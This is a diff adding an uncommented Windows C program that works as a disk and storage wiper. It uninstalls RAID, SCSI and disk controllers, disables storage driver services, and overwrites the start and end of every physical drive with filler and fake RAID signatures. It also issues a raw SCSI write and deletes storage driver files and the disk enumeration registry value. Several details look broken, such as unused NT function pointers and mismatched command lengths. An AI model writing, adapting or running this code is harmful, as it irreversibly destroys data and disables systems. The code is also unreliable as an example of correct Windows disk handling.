@@ -1,0 +1,155 @@
+#include <windows.h>
+#include <winioctl.h>
+#include <setupapi.h>
+#pragma comment(lib, "setupapi.lib")
+
+typedef NTSTATUS (NTAPI *fnNtOpenFile)(PHANDLE, ACCESS_MASK, PVOID, PVOID, ULONG, ULONG);
+typedef NTSTATUS (NTAPI *fnNtWriteFile)(HANDLE, HANDLE, PVOID, PVOID, PVOID, PVOID, ULONG, PLARGE_INTEGER, PVOID);
+typedef NTSTATUS (NTAPI *fnNtClose)(HANDLE);
+
+fnNtOpenFile pNOF;
+fnNtWriteFile pNWF;
+fnNtClose pNC;
+
+void DestroyRaidMetadata(HANDLE h) {
+    DWORD written;
+    BYTE* buf = (BYTE*)VirtualAlloc(NULL, 1048576, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+    
+    DISK_GEOMETRY geom;
+    DeviceIoControl(h, IOCTL_DISK_GET_DRIVE_GEOMETRY, NULL, 0, &geom, sizeof(geom), &written, NULL);
+    DWORD64 totalSectors = geom.Cylinders.QuadPart * geom.TracksPerCylinder * geom.SectorsPerTrack;
+    DWORD64 totalBytes = totalSectors * geom.BytesPerSector;
+    
+    memset(buf, 0xDE, 1048576);
+    
+    SetFilePointer(h, 0, NULL, FILE_BEGIN);
+    for (int i = 0; i < 64; i++) WriteFile(h, buf, 1048576, &written, NULL);
+    
+    SetFilePointer(h, totalBytes - (64 * 1048576), NULL, FILE_BEGIN);
+    for (int i = 0; i < 64; i++) WriteFile(h, buf, 1048576, &written, NULL);
+    
+    char raidSignatures[][16] = {"Intel Raid", "Adaptec", "LSI Logic", "DDF", "SNIA DDF", "AMD RAID", "NVIDIA STRIPE", "VIA RAID", "SILICON", "PROMISE", "HP SMART", "DELL PERC", "IBM SERVERAID", "3WARE", "AREKA", "HIGHPOINT"};
+    for (int s = 0; s < 16; s++) {
+        for (int sec = 0; sec < 100000; sec += 256) {
+            memset(buf, 0, 512);
+            memcpy(buf, raidSignatures[s], strlen(raidSignatures[s]));
+            SetFilePointer(h, sec * 512, NULL, FILE_BEGIN);
+            WriteFile(h, buf, 512, &written, NULL);
+        }
+    }
+    
+    for (int i = 0; i < 1024; i++) {
+        memset(buf, 0xFF, 512);
+        SetFilePointer(h, i * 512, NULL, FILE_BEGIN);
+        WriteFile(h, buf, 512, &written, NULL);
+    }
+    
+    VirtualFree(buf, 0, MEM_RELEASE);
+}
+
+void DestroyRaidController() {
+    HDEVINFO devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_SCSIADAPTER, NULL, NULL, DIGCF_PRESENT);
+    if (devInfo == INVALID_HANDLE_VALUE) devInfo = SetupDiGetClassDevsA(&GUID_DEVCLASS_HDC, NULL, NULL, DIGCF_PRESENT);
+    if (devInfo == INVALID_HANDLE_VALUE) return;
+    
+    SP_DEVINFO_DATA devData;
+    devData.cbSize = sizeof(SP_DEVINFO_DATA);
+    
+    for (DWORD i = 0; SetupDiEnumDeviceInfo(devInfo, i, &devData); i++) {
+        CHAR devID[256];
+        SetupDiGetDeviceInstanceIdA(devInfo, &devData, devID, 256, NULL);
+        if (strstr(devID, "RAID") || strstr(devID, "RAID") || strstr(devID, "SCSI") || strstr(devID, "LSI") || strstr(devID, "ADAPTEC") || strstr(devID, "INTEL") || strstr(devID, "AMD") || strstr(devID, "NVIDIA") || strstr(devID, "MARVELL") || strstr(devID, "BROADCOM") || strstr(devID, "HP") || strstr(devID, "DELL") || strstr(devID, "IBM")) {
+            SetupDiSetClassInstallParamsA(devInfo, &devData, NULL, 0);
+            SetupDiCallClassInstaller(DIF_REMOVE, devInfo, &devData);
+        }
+    }
+    SetupDiDestroyDeviceInfoList(devInfo);
+}
+
+void DisableRaidDrivers() {
+    HKEY hKey;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services", 0, KEY_ENUMERATE_SUB_KEYS, &hKey);
+    char subKey[256];
+    DWORD index = 0;
+    DWORD size = 256;
+    while (RegEnumKeyExA(hKey, index++, subKey, &size, NULL, NULL, NULL, NULL) == ERROR_SUCCESS) {
+        if (strstr(subKey, "raid") || strstr(subKey, "iaStor") || strstr(subKey, "LSI") || strstr(subKey, "ADP") || strstr(subKey, "Mega") || strstr(subKey, "nvraid") || strstr(subKey, "amdsata") || strstr(subKey, "storahci")) {
+            HKEY hSvc;
+            char path[512];
+            snprintf(path, 512, "SYSTEM\\CurrentControlSet\\Services\\%s", subKey);
+            RegOpenKeyExA(HKEY_LOCAL_MACHINE, path, 0, KEY_SET_VALUE, &hSvc);
+            if (hSvc) {
+                DWORD val = 4;
+                RegSetValueExA(hSvc, "Start", 0, REG_DWORD, (BYTE*)&val, 4);
+                RegCloseKey(hSvc);
+            }
+        }
+        size = 256;
+    }
+    RegCloseKey(hKey);
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNOF = (fnNtOpenFile)GetProcAddress(ntdll, "NtOpenFile");
+    pNWF = (fnNtWriteFile)GetProcAddress(ntdll, "NtWriteFile");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    DestroyRaidController();
+    DisableRaidDrivers();
+    
+    HANDLE hDevices[8];
+    int numDevices = 0;
+    for (int i = 0; i < 8; i++) {
+        char path[64];
+        snprintf(path, 64, "\\\\.\\PhysicalDrive%d", i);
+        HANDLE h = CreateFileA(path, GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+        if (h != INVALID_HANDLE_VALUE) {
+            DestroyRaidMetadata(h);
+            hDevices[numDevices++] = h;
+        }
+    }
+    
+    for (int d = 0; d < numDevices; d++) CloseHandle(hDevices[d]);
+    
+    HANDLE hRaid = CreateFileA("\\\\.\\SCSI0:", GENERIC_READ|GENERIC_WRITE, FILE_SHARE_READ|FILE_SHARE_WRITE, NULL, OPEN_EXISTING, 0, NULL);
+    if (hRaid != INVALID_HANDLE_VALUE) {
+        SCSI_PASS_THROUGH_DIRECT sptd;
+        memset(&sptd, 0, sizeof(sptd));
+        sptd.Length = sizeof(sptd);
+        sptd.PathId = 0;
+        sptd.TargetId = 0;
+        sptd.Lun = 0;
+        sptd.CdbLength = 6;
+        sptd.DataIn = SCSI_IOCTL_DATA_OUT;
+        sptd.DataTransferLength = 512;
+        BYTE* buf = (BYTE*)VirtualAlloc(NULL, 512, MEM_COMMIT|MEM_RESERVE, PAGE_READWRITE);
+        memset(buf, 0xFF, 512);
+        sptd.DataBuffer = buf;
+        sptd.TimeOutValue = 30;
+        BYTE cdb[16] = {0x2A,0,0,0,0,0,0,0,8,0};
+        memcpy(sptd.Cdb, cdb, 10);
+        DWORD ret;
+        DeviceIoControl(hRaid, IOCTL_SCSI_PASS_THROUGH_DIRECT, &sptd, sizeof(sptd), NULL, 0, &ret, NULL);
+        VirtualFree(buf, 0, MEM_RELEASE);
+        CloseHandle(hRaid);
+    }
+    
+    DeleteFileA("C:\\Windows\\System32\\drivers\\iaStor.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\iaStorA.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\iaStorV.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\LSI_SAS.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\megasas.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\nvraid.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\amdsata.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\storahci.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\percsas.sys");
+    DeleteFileA("C:\\Windows\\System32\\drivers\\adp94xx.sys");
+    
+    DWORD temp;
+    HKEY hKey;
+    RegOpenKeyExA(HKEY_LOCAL_MACHINE, "SYSTEM\\CurrentControlSet\\Services\\disk\\Enum", 0, KEY_SET_VALUE, &hKey);
+    if (hKey) { RegDeleteValueA(hKey, "0"); RegCloseKey(hKey); }
+    
+    return 0;
+}
